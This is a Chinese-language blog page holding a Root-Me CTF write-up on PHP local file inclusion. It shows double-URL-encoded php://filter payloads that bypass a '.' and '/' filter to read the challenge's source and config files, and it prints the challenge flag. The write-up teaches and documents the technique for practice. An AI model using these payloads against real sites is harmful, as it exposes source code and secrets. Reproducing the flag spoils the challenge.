@@ -1,0 +1,590 @@
+
+<!doctype html>
+<html lang="zh-CN">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="EXP 技术博客">
+  
+  <title>【Root-Me】 Local File Inclusion - Double encoding | 眈眈探求</title>
+  <link rel="alternate" type="application/atom+xml" title="眈眈探求 RSS" href="/atom.xml">
+  
+    <link rel="icon" type="image/png" sizes="64x64" href="/images/brand/exp-hacker-favicon-eyes.png?v=exp-hacker-20261208-eyes">
+  
+  <link rel="shortcut icon" href="/favicon.ico?v=exp-hacker-20261208-eyes">
+  <link rel="apple-touch-icon" sizes="180x180" href="/apple-touch-icon.png?v=exp-hacker-20261208-eyes">
+  <link rel="stylesheet" href="/workspace.css?v=39acecbf2345">
+  
+  
+    <link rel="preconnect" href="https://cdn.jsdelivr.net">
+    <meta name="workspace-image-cdn" content="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master" data-root="/">
+  
+  <script>
+    const coverPreference = document.cookie.match(/(?:^|;\s*)exp_cover=(on|off)(?:;|$)/);
+    const densityPreference = document.cookie.match(/(?:^|;\s*)exp_density=(compact|standard|relaxed)(?:;|$)/);
+    document.documentElement.dataset.cover = coverPreference?.[1] || 'on';
+    document.documentElement.dataset.density = densityPreference?.[1] || 'relaxed';
+    const imageCDN = document.querySelector('meta[name="workspace-image-cdn"]');
+    if (imageCDN) {
+      const prefix = imageCDN.content + '/';
+      document.addEventListener('error', event => {
+        const image = event.target;
+        if (!(image instanceof HTMLImageElement)) return;
+        const source = image.currentSrc || image.src;
+        if (source.startsWith(prefix)) {
+          image.removeAttribute('srcset');
+          image.src = imageCDN.dataset.root + source.slice(prefix.length);
+        }
+      }, true);
+    }
+  </script>
+  
+    <script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-4642672915857408" crossorigin="anonymous" onerror="document.documentElement.dataset.adsUnavailable='true';document.dispatchEvent(new Event('workspace:adsunavailable'))"></script>
+  
+<meta name="generator" content="Hexo 5.1.1"><link rel="stylesheet" href="/css/prism-tomorrow.css" type="text/css">
+<link rel="stylesheet" href="/css/prism-line-numbers.css" type="text/css"></head>
+<body>
+  <a class="skip-link" href="#workspace-main">跳到内容</a>
+  <header class="topbar">
+    <button id="nav-toggle" aria-label="切换导航" aria-controls="explorer" aria-expanded="false">☰</button>
+    <a class="brand" href="/">
+      <img src="/images/brand/exp-hacker-favicon-eyes.png" alt="">
+      <span>眈眈探求</span>
+    </a>
+    <button id="search-toggle" class="search-toggle"><span>⌕ 搜索文章</span><kbd>Ctrl K</kbd></button>
+    <details class="settings">
+      <summary>设置</summary>
+      <div class="settings-panel">
+        <label><input id="cover-toggle" type="checkbox"> 显示文章封面</label>
+        <label>阅读密度
+          <select id="density">
+            <option value="relaxed">舒展</option>
+            <option value="standard">标准</option>
+            <option value="compact">紧凑</option>
+          </select>
+        </label>
+      </div>
+    </details>
+    
+      <a class="github-link" target="_blank" rel="noopener" href="https://github.com/lyy289065406/exp-blog">Fork Me</a>
+    
+  </header>
+  
+  
+  <div class="shell">
+    <nav class="rail" aria-label="主导航">
+      
+        <a href="/" title="推荐首页" aria-label="推荐首页">⌂</a>
+      
+        <a href="/categories/" title="分类" aria-label="分类">▤</a>
+      
+        <a href="/tags/" title="标签" aria-label="标签">#</a>
+      
+        <a href="/archives/" title="归档" aria-label="归档">◷</a>
+      
+        <a href="/about/" title="关于" aria-label="关于">ⓘ</a>
+      
+        <a href="/friends/" title="公开项目" aria-label="公开项目"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#repositories"></use></svg>
+</a>
+      
+      <div class="rail-social" role="group" aria-label="联系与订阅">
+        <a href="https://github.com/lyy289065406" title="GitHub" aria-label="GitHub" target="_blank" rel="noopener noreferrer"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#github"></use></svg>
+</a>
+        <a href="mailto:exp.lqb@foxmail.com" title="邮箱" aria-label="邮箱"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#mail"></use></svg>
+</a>
+        <a href="https://wpa.qq.com/msgrd?v=3&amp;uin=289065406&amp;site=qq&amp;menu=yes" title="QQ" aria-label="QQ" target="_blank" rel="noopener noreferrer"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#qq"></use></svg>
+</a>
+        <button id="wechat-toggle" type="button" aria-label="微信公众号" aria-expanded="false" aria-controls="wechat-card" popovertarget="wechat-card"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#wechat"></use></svg>
+</button>
+        <a href="/atom.xml" title="RSS 订阅" aria-label="RSS 订阅"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#rss"></use></svg>
+</a>
+      </div>
+    </nav>
+    <aside id="explorer" class="explorer">
+      <h2>资源管理器</h2>
+      
+        
+
+  <nav class="site-menu" aria-label="博客菜单">
+    
+      
+      
+        <details class="site-menu-group">
+          <summary>爬虫工具</summary>
+          <div class="site-submenu">
+            <a target="_blank" rel="noopener" href="https://exp-tools.github.io/threat-broadcast/">威胁情报</a><a target="_blank" rel="noopener" href="https://exp-tools.github.io/steam-discount/">STEAM 特惠</a>
+          </div>
+        </details>
+      
+    
+      
+      
+        <details class="site-menu-group">
+          <summary>娱乐资源</summary>
+          <div class="site-submenu">
+            <a target="_blank" rel="noopener" href="https://exp-games.github.io/OldGame-Roms/">怀旧游戏</a><a target="_blank" rel="noopener" href="https://exp-games.github.io/Pokemon-Roms/">口袋妖怪</a><a target="_blank" rel="noopener" href="https://exp-res.github.io/film-tv/">经典影视</a>
+          </div>
+        </details>
+      
+    
+      
+      
+        <details class="site-menu-group">
+          <summary>专题教程</summary>
+          <div class="site-submenu">
+            <a href="https://exp-blog.com/categories/%E4%BB%99%E5%A2%83%E4%BC%A0%E8%AF%B4/">仙境传说</a><a href="https://exp-blog.com/categories/AI/">人工智能</a><a href="https://exp-blog.com/categories/%E9%9F%B3%E4%B9%90/">流行声乐</a><a href="https://exp-blog.com/safe/ctf/ctf-jie-ti-bao-gao-dao-hang/">CTF 解题报告</a><a href="https://exp-blog.com/algorithm/poj-shi-ti-fen-lei/">POJ 解题报告</a>
+          </div>
+        </details>
+      
+    
+      
+      
+        <details class="site-menu-group">
+          <summary>关于</summary>
+          <div class="site-submenu">
+            <a href="/about">关于我</a><a href="/contact">文章解锁指引</a><a target="_blank" rel="noopener" href="https://github.com/sponsors/lyy289065406">请我舔冻柠</a><a target="_blank" rel="noopener" href="https://lyy289065406.github.io/sponsor/">请我饮早茶</a><a target="_blank" rel="noopener" href="https://ko-fi.com/exppoc">请我喝咖啡</a>
+          </div>
+        </details>
+      
+    
+      
+      
+        <a target="_blank" rel="noopener" href="https://exp-tools.github.io/site-package/">站长工具</a>
+      
+    
+  </nav>
+
+
+      
+      <h3>技术分类</h3>
+      <nav aria-label="技术分类">
+        <ul class="tree-list">
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E4%BB%99%E5%A2%83%E4%BC%A0%E8%AF%B4/">仙境传说</a>
+              <span class="tree-list-count">43</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/AI/">AI</a>
+              <span class="tree-list-count">33</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%AE%97%E6%B3%95/">算法</a>
+              <span class="tree-list-count">156</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E9%87%91%E8%9E%8D/">金融</a>
+              <span class="tree-list-count">2</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%BD%91%E7%BB%9C%E5%8D%8F%E8%AE%AE/">网络协议</a>
+              <span class="tree-list-count">5</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/CTF/">CTF</a>
+              <span class="tree-list-count">114</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%AE%89%E5%85%A8/">安全</a>
+              <span class="tree-list-count">11</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%9C%B0%E5%A4%96%E6%8E%A2%E7%B4%A2/">地外探索</a>
+              <span class="tree-list-count">1</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%BC%80%E5%8F%91-%E5%B7%A5%E5%85%B7/">开发/工具</a>
+              <span class="tree-list-count">12</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%BC%80%E5%8F%91-%E8%AF%AD%E8%A8%80/">开发/语言</a>
+              <span class="tree-list-count">19</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E6%97%85%E8%A1%8C/">旅行</a>
+              <span class="tree-list-count">7</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%AE%B9%E5%99%A8/">容器</a>
+              <span class="tree-list-count">4</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E8%BD%AF%E4%BB%B6%E9%85%8D%E7%BD%AE%E7%AE%A1%E7%90%86/">软件配置管理</a>
+              <span class="tree-list-count">10</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E6%B7%B1%E5%BA%A6%E5%AD%A6%E4%B9%A0/">深度学习</a>
+              <span class="tree-list-count">2</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E6%95%B0%E6%8D%AE%E5%BA%93/">数据库</a>
+              <span class="tree-list-count">2</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%BD%91%E7%AB%99%E5%BB%BA%E8%AE%BE/">网站建设</a>
+              <span class="tree-list-count">16</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%B3%BB%E7%BB%9F%E5%B7%A5%E7%A8%8B/">系统工程</a>
+              <span class="tree-list-count">6</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%B3%BB%E7%BB%9F%E6%9E%B6%E6%9E%84/">系统架构</a>
+              <span class="tree-list-count">3</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%BF%83%E8%B7%AF%E5%8E%86%E7%A8%8B/">心路历程</a>
+              <span class="tree-list-count">15</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E9%9F%B3%E4%B9%90/">音乐</a>
+              <span class="tree-list-count">31</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E6%B8%B8%E6%88%8F%E5%BC%80%E5%8F%91/">游戏开发</a>
+              <span class="tree-list-count">6</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%88%AC%E8%99%AB/">爬虫</a>
+              <span class="tree-list-count">3</span>
+            </li>
+          
+        </ul>
+      </nav>
+      
+    </aside>
+    <div class="editor">
+      <nav class="tabs" id="workspace-tabs" aria-label="打开的页面">
+        <a class="tab" href="/">⌂ 推荐首页</a>
+        
+          <span class="tab" aria-current="page">【Root-Me】 Local File Inclusion - Double encoding</span>
+        
+      </nav>
+      <main id="workspace-main">
+<div class="reading has-outline">
+  <article id="workspace-article" 
+    data-copy-min="120"
+    data-copy-origin="眈眈探求" data-copy-author="EXP"
+    data-copy-url="https://exp-blog.com/safe/ctf/rootme/web-server/local-file-inclusion-double-encoding/" data-copy-description="本文章著作权归作者所有，任何形式的转载都请注明出处。"
+  >
+    <div class="breadcrumb">
+      <a href="/archives/">文章</a>
+      
+        / <a href="/categories/CTF/">CTF</a>
+      
+    </div>
+    <h1>【Root-Me】 Local File Inclusion - Double encoding</h1>
+    <p class="meta">EXP · 2019-02-12</p>
+    
+      <div class="prose" id="article-body"><ul>
+<li>来源：<a target="_blank" rel="noopener" href="https://www.root-me.org/">Root-Me</a></li>
+<li>题型：<a target="_blank" rel="noopener" href="https://www.root-me.org/en/Challenges/Web-Server/">Web-Server</a></li>
+<li>题目：<a target="_blank" rel="noopener" href="https://www.root-me.org/en/Challenges/Web-Server/Local-File-Inclusion-Double-encoding">Local File Inclusion - Double encoding</a></li>
+<li>分数：30 Points</li>
+</ul>
+<hr>
+<p>PHP 的 LFI 漏洞，前置知识参考这篇文章：【<a target="_blank" rel="noopener" href="https://medium.com/@Aptive/local-file-inclusion-lfi-web-application-penetration-testing-cc9dc8dd3601">Local File Inclusion (LFI) — Web Application Penetration Testing</a>】</p>
+<p>这题是 【<a href="https://exp-blog.com/safe/ctf/rootme/web-server/php-filters/">PHP filters</a>】 的进阶版（未做的建议先做），除了掌握 LFI 之外，还需掌握 <strong>双重编码</strong> 的知识，相关知识点可查看 <a target="_blank" rel="noopener" href="https://www.owasp.org/index.php/Double_Encoding">这里</a> </p>
+<hr>
+<p>注意到题目有个提示：<code>Find the validation password in the source files of the website.</code></p>
+<p>翻译过来就是让我们从 <strong>源码文件</strong> 中找到密码，亦即我们的第一个目标是找到页面源码。</p>
+<hr>
+<p>开启挑战后，发现随着点击 <code>Home</code> 、<code>CV</code> 、<code>Contact</code> ， 页面 URL 的参数也会随之变化为 <code>index.php?page=home</code> 、 <code>index.php?page=cv</code> 、 <code>index.php?page=contact</code> 。</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/local-file-inclusion-double-encoding/imgs/01.png"></p>
+<p>尝试输入不存在的参数值 <code>index.php?page=admin</code> ，从页面提示的 Warning 知道代码使用了 <code>include</code> 特性，而且会自动把输入的参数拼接 <code>.inc.php</code> 后缀作为文件名，再由 <code>include</code> 包含进页面。</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/local-file-inclusion-double-encoding/imgs/02.png"></p>
+<p>从这种种迹象来看，其实已经满足了 LFI 的条件。</p>
+<p>结合 【<a href="https://exp-blog.com/safe/ctf/rootme/web-server/php-filters/">PHP filters</a>】 的解题经验，要读取页面源码，可以使用 <code>php://filter</code> 特性。例如要读取 home 页面的源码，可构造这样的 payload ：</p>
+<p><code>index.php?page=php://filter/convert.base64-encode/resource=home</code></p>
+<p>但是很不幸地，这题应该是对某些字符做了过滤，马上就提示检测到攻击：<code>Attack detected.</code></p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/local-file-inclusion-double-encoding/imgs/03.png"></p>
+<p>尝试多次发现，在 <code>index.php?page=</code> 后面的内容如果有 <code>.</code> 或 <code>/</code> 就会触发 <code>Attack detected.</code> ，看样子应该是防止路径穿越。</p>
+<p>于是尝试对 <code>.</code> 和 <code>/</code> 进行 URL 编码，看看能不能绕过，即重新构造 payload ：</p>
+<p><code>index.php?page=php:%2f%2ffilter%2fconvert%2ebase64-encode%2fresource=home</code></p>
+<p>但依然会触发 <code>Attack detected.</code></p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/local-file-inclusion-double-encoding/imgs/04.png"></p>
+<p>此时联想到题目的提示 <strong>双重编码</strong>，亦即对 <code>.</code> 和 <code>/</code> 字符进行两次 URL 编码处理（其实第二次编码是针对字符 <code>%</code>） ，于是有这样的编码表：</p>
+<table>
+<thead>
+<tr>
+<th align="center">原字符</th>
+<th align="center">一次 URL 编码</th>
+<th align="center">二次 URL 编码</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="center"><code>.</code></td>
+<td align="center"><code>%2e</code></td>
+<td align="center"><code>%252e</code></td>
+</tr>
+<tr>
+<td align="center"><code>/</code></td>
+<td align="center"><code>%2f</code></td>
+<td align="center"><code>%252f</code></td>
+</tr>
+</tbody></table>
+<p>由此得到新的 payload 如下：</p>
+<p><code>php:%252f%252ffilter%252fconvert%252ebase64-encode%252fresource=home</code></p>
+<p>成功绕过检测，得到 Base64 编码后的页面源码。</p>
+<pre class="line-numbers language-base64"><code class="language-base64">PD9waHAgaW5jbHVkZSgiY29uZi5pbmMucGhwIik7ID8+CjwhRE9DVFlQRSBodG1sPgo8aHRtbD4KICA8aGVhZD4KICAgIDxtZXRhIGNoYXJzZXQ9InV0Zi04Ij4KICAgIDx0aXRsZT5KLiBTbWl0aCAtIEhvbWU8L3RpdGxlPgogIDwvaGVhZD4KICA8Ym9keT4KICAgIDw/PSAkY29uZlsnZ2xvYmFsX3N0eWxlJ10gPz4KICAgIDxuYXY+CiAgICAgIDxhIGhyZWY9ImluZGV4LnBocD9wYWdlPWhvbWUiIGNsYXNzPSJhY3RpdmUiPkhvbWU8L2E+CiAgICAgIDxhIGhyZWY9ImluZGV4LnBocD9wYWdlPWN2Ij5DVjwvYT4KICAgICAgPGEgaHJlZj0iaW5kZXgucGhwP3BhZ2U9Y29udGFjdCI+Q29udGFjdDwvYT4KICAgIDwvbmF2PgogICAgPGRpdiBpZD0ibWFpbiI+CiAgICAgIDw/PSAkY29uZlsnaG9tZSddID8+CiAgICA8L2Rpdj4KICA8L2JvZHk+CjwvaHRtbD4K<span aria-hidden="true" class="line-numbers-rows"><span></span></span></code></pre>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/local-file-inclusion-double-encoding/imgs/05.png"></p>
+<p>解码后得到页面源码：</p>
+<pre class="line-numbers language-php"><code class="language-php"><span class="token delimiter">&lt;?php</span> <span class="token keyword">include</span><span class="token punctuation">(</span><span class="token string">"conf.inc.php"</span><span class="token punctuation">)</span><span class="token punctuation">;</span> <span class="token delimiter">?></span>
+<span class="token markup"><span class="token doctype">&lt;!DOCTYPE html></span></span>
+<span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>html</span><span class="token punctuation">></span></span></span>
+  <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>head</span><span class="token punctuation">></span></span></span>
+    <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>meta</span> <span class="token attr-name">charset</span><span class="token attr-value"><span class="token punctuation">=</span><span class="token punctuation">"</span>utf-8<span class="token punctuation">"</span></span><span class="token punctuation">></span></span></span>
+    <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>title</span><span class="token punctuation">></span></span></span>J<span class="token punctuation">.</span> Smith <span class="token operator">-</span> Home<span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>title</span><span class="token punctuation">></span></span></span>
+  <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>head</span><span class="token punctuation">></span></span></span>
+  <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>body</span><span class="token punctuation">></span></span></span>
+    <span class="token delimiter">&lt;?</span><span class="token operator">=</span> <span class="token variable">$conf</span><span class="token punctuation">[</span><span class="token string">'global_style'</span><span class="token punctuation">]</span> <span class="token delimiter">?></span>
+    <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>nav</span><span class="token punctuation">></span></span></span>
+      <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>a</span> <span class="token attr-name">href</span><span class="token attr-value"><span class="token punctuation">=</span><span class="token punctuation">"</span>index.php?page<span class="token punctuation">=</span>home<span class="token punctuation">"</span></span> <span class="token attr-name">class</span><span class="token attr-value"><span class="token punctuation">=</span><span class="token punctuation">"</span>active<span class="token punctuation">"</span></span><span class="token punctuation">></span></span></span>Home<span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>a</span><span class="token punctuation">></span></span></span>
+      <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>a</span> <span class="token attr-name">href</span><span class="token attr-value"><span class="token punctuation">=</span><span class="token punctuation">"</span>index.php?page<span class="token punctuation">=</span>cv<span class="token punctuation">"</span></span><span class="token punctuation">></span></span></span><span class="token constant">CV</span><span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>a</span><span class="token punctuation">></span></span></span>
+      <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>a</span> <span class="token attr-name">href</span><span class="token attr-value"><span class="token punctuation">=</span><span class="token punctuation">"</span>index.php?page<span class="token punctuation">=</span>contact<span class="token punctuation">"</span></span><span class="token punctuation">></span></span></span>Contact<span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>a</span><span class="token punctuation">></span></span></span>
+    <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>nav</span><span class="token punctuation">></span></span></span>
+    <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>div</span> <span class="token attr-name">id</span><span class="token attr-value"><span class="token punctuation">=</span><span class="token punctuation">"</span>main<span class="token punctuation">"</span></span><span class="token punctuation">></span></span></span>
+      <span class="token delimiter">&lt;?</span><span class="token operator">=</span> <span class="token variable">$conf</span><span class="token punctuation">[</span><span class="token string">'home'</span><span class="token punctuation">]</span> <span class="token delimiter">?></span>
+    <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>div</span><span class="token punctuation">></span></span></span>
+  <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>body</span><span class="token punctuation">></span></span></span>
+<span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>html</span><span class="token punctuation">></span></span></span><span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p>虽然 home 的页面源码并无写入了密码，但从第一行的 <code>&lt;?php include("conf.inc.php"); ?&gt;</code> 知道存在一个 <code>conf.inc.php</code> 配置文件，猜测密码很可能就在其中。</p>
+<p>为了读取 <code>conf.inc.php</code> 的源码，可以构造这样的 payload ：</p>
+<p><code>index.php?page=php://filter/convert.base64-encode/resource=conf.inc.php</code></p>
+<p>但从前面的测试已经知道，代码会自动添加后缀，因此去掉 <code>.inc.php</code> ：</p>
+<p><code>index.php?page=php://filter/convert.base64-encode/resource=conf</code></p>
+<p>最后对其进行双重 URL 编码，得到最终的 payload 为：</p>
+<p><code>index.php?page=php:%252f%252ffilter%252fconvert%252ebase64-encode%252fresource=conf</code></p>
+<p>输入 payload 得到 Base64  <code>conf.inc.php</code> 配置文件的编码内容：</p>
+<pre><code>PD9waHAKICAkY29uZiA9IFsKICAgICJmbGFnIiAgICAgICAgPT4gIlRoMXNJc1RoM0ZsNGchIiwKICAgICJob21lIiAgICAgICAgPT4gJzxoMj5XZWxjb21lPC9oMj4KICAgIDxkaXY+V2VsY29tZSBvbiBteSBwZXJzb25hbCB3ZWJzaXRlICE8L2Rpdj4nLAogICAgImN2IiAgICAgICAgICA9PiBbCiAgICAgICJnZW5kZXIiICAgICAgPT4gdHJ1ZSwKICAgICAgImJpcnRoIiAgICAgICA9PiA0NDE3NTk2MDAsCiAgICAgICJqb2JzIiAgICAgICAgPT4gWwogICAgICAgIFsKICAgICAgICAgICJ0aXRsZSIgICAgID0+ICJDb2ZmZWUgZGV2ZWxvcGVyIEBNZWdhdXBsb2FkIiwKICAgICAgICAgICJkYXRlIiAgICAgID0+ICIwMS8yMDEwIgogICAgICAgIF0sCiAgICAgICAgWwogICAgICAgICAgInRpdGxlIiAgICAgPT4gIkJlZCB0ZXN0ZXIgQFlvdXJNb20ncyIsCiAgICAgICAgICAiZGF0ZSIgICAgICA9PiAiMDMvMjAxMSIKICAgICAgICBdLAogICAgICAgIFsKICAgICAgICAgICJ0aXRsZSIgICAgID0+ICJCZWVyIGRyaW5rZXIgQE5lYXJlc3RCYXIiLAogICAgICAgICAgImRhdGUiICAgICAgPT4gIjEwLzIwMTQiCiAgICAgICAgXQogICAgICBdCiAgICBdLAogICAgImNvbnRhY3QiICAgICAgID0+IFsKICAgICAgImZpcnN0bmFtZSIgICAgID0+ICJKb2huIiwKICAgICAgImxhc3RuYW1lIiAgICAgID0+ICJTbWl0aCIsCiAgICAgICJwaG9uZSIgICAgICAgICA9PiAiMDEgMzMgNzEgMDAgMDEiLAogICAgICAibWFpbCIgICAgICAgICAgPT4gImpvaG4uc21pdGhAdGhlZ2FtZS5jb20iCiAgICBdLAogICAgImdsb2JhbF9zdHlsZSIgID0+ICc8c3R5bGUgbWVkaWE9InNjcmVlbiI+CiAgICAgIGJvZHl7CiAgICAgICAgYmFja2dyb3VuZDogcmdiKDIzMSwgMjMxLCAyMzEpOwogICAgICAgIGZvbnQtZmFtaWx5OiBUYWhvbWEsVmVyZGFuYSxTZWdvZSxzYW5zLXNlcmlmOwogICAgICAgIGZvbnQtc2l6ZTogMTRweDsKICAgICAgfQogICAgICBkaXYjbWFpbnsKICAgICAgICBwYWRkaW5nOiAyMHB4IDEwcHg7CiAgICAgIH0KICAgICAgbmF2ewogICAgICAgIGJvcmRlcjogMXB4IHNvbGlkIHJnYigxMDEsIDEwMSwgMTAxKTsKICAgICAgICBmb250LXNpemU6IDA7CiAgICAgIH0KICAgICAgbmF2IGF7CiAgICAgICAgZm9udC1zaXplOiAxNHB4OwogICAgICAgIHBhZGRpbmc6IDVweCAxMHB4OwogICAgICAgIGJveC1zaXppbmc6IGJvcmRlci1ib3g7CiAgICAgICAgZGlzcGxheTogaW5saW5lLWJsb2NrOwogICAgICAgIHRleHQtZGVjb3JhdGlvbjogbm9uZTsKICAgICAgICBjb2xvcjogIzU1NTsKICAgICAgfQogICAgICBuYXYgYS5hY3RpdmV7CiAgICAgICAgY29sb3I6ICNmZmY7CiAgICAgICAgYmFja2dyb3VuZDogcmdiKDExOSwgMTM4LCAxNDQpOwogICAgICB9CiAgICAgIG5hdiBhOmhvdmVyewogICAgICAgIGNvbG9yOiAjZmZmOwogICAgICAgIGJhY2tncm91bmQ6IHJnYigxMTksIDEzOCwgMTQ0KTsKICAgICAgfQogICAgICBoMnsKICAgICAgICBtYXJnaW4tdG9wOjA7CiAgICAgIH0KICAgICAgPC9zdHlsZT4nCiAgXTsK</code></pre>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/local-file-inclusion-double-encoding/imgs/06.png"></p>
+<p>解码后得到真正的源码，其中的 <code>flag</code> 就是密码，完成挑战：</p>
+<pre class="line-numbers language-php"><code class="language-php"><span class="token delimiter">&lt;?php</span>
+  <span class="token variable">$conf</span> <span class="token operator">=</span> <span class="token punctuation">[</span>
+    <span class="token string">"flag"</span>        <span class="token operator">=</span><span class="token operator">></span> <span class="token string">"Th1sIsTh3Fl4g!"</span><span class="token punctuation">,</span>
+    <span class="token string">"home"</span>        <span class="token operator">=</span><span class="token operator">></span> '<span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>h2</span><span class="token punctuation">></span></span></span>Welcome<span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>h2</span><span class="token punctuation">></span></span></span>
+    <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>div</span><span class="token punctuation">></span></span></span>Welcome on my personal website <span class="token operator">!</span><span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>div</span><span class="token punctuation">></span></span></span>'<span class="token punctuation">,</span>
+    <span class="token string">"cv"</span>          <span class="token operator">=</span><span class="token operator">></span> <span class="token punctuation">[</span>
+      <span class="token string">"gender"</span>      <span class="token operator">=</span><span class="token operator">></span> <span class="token boolean">true</span><span class="token punctuation">,</span>
+      <span class="token string">"birth"</span>       <span class="token operator">=</span><span class="token operator">></span> <span class="token number">441759600</span><span class="token punctuation">,</span>
+      <span class="token string">"jobs"</span>        <span class="token operator">=</span><span class="token operator">></span> <span class="token punctuation">[</span>
+        <span class="token punctuation">[</span>
+          <span class="token string">"title"</span>     <span class="token operator">=</span><span class="token operator">></span> <span class="token string">"Coffee developer @Megaupload"</span><span class="token punctuation">,</span>
+          <span class="token string">"date"</span>      <span class="token operator">=</span><span class="token operator">></span> <span class="token string">"01/2010"</span>
+        <span class="token punctuation">]</span><span class="token punctuation">,</span>
+        <span class="token punctuation">[</span>
+          <span class="token string">"title"</span>     <span class="token operator">=</span><span class="token operator">></span> <span class="token string">"Bed tester @YourMom's"</span><span class="token punctuation">,</span>
+          <span class="token string">"date"</span>      <span class="token operator">=</span><span class="token operator">></span> <span class="token string">"03/2011"</span>
+        <span class="token punctuation">]</span><span class="token punctuation">,</span>
+        <span class="token punctuation">[</span>
+          <span class="token string">"title"</span>     <span class="token operator">=</span><span class="token operator">></span> <span class="token string">"Beer drinker @NearestBar"</span><span class="token punctuation">,</span>
+          <span class="token string">"date"</span>      <span class="token operator">=</span><span class="token operator">></span> <span class="token string">"10/2014"</span>
+        <span class="token punctuation">]</span>
+      <span class="token punctuation">]</span>
+    <span class="token punctuation">]</span><span class="token punctuation">,</span>
+    <span class="token string">"contact"</span>       <span class="token operator">=</span><span class="token operator">></span> <span class="token punctuation">[</span>
+      <span class="token string">"firstname"</span>     <span class="token operator">=</span><span class="token operator">></span> <span class="token string">"John"</span><span class="token punctuation">,</span>
